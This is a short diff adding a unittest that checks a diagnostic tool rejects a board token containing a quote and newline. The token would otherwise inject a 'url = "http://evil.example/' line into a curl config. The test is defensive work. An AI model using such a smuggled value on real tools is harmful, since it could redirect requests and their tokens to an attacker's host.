@@ -94,6 +94,14 @@ class Doctor(unittest.TestCase):
         r = self.run_doctor("http://127.0.0.1:9")
         self.assertEqual(r.returncode, 2); self.assertIn("no board answers", r.stdout + r.stderr)
 
+    def test_a_token_with_a_quote_or_newline_never_reaches_the_curl_config(self):
+        b = Board(ROWS_OK); self.addCleanup(b.stop)
+        self.docker([])
+        r = self.run_doctor(b.url, token='x"\nurl = "http://evil.example/')
+        self.assertEqual(r.returncode, 2)
+        self.assertIn("characters a board token does not have", r.stdout + r.stderr)
+        self.assertEqual([p for p, _ in b.seen if p == "/api/forge/check"], [])
+
     def test_a_token_the_board_refuses_is_said_and_never_printed(self):
         b = Board(ROWS_OK); self.addCleanup(b.stop)
         self.docker([])
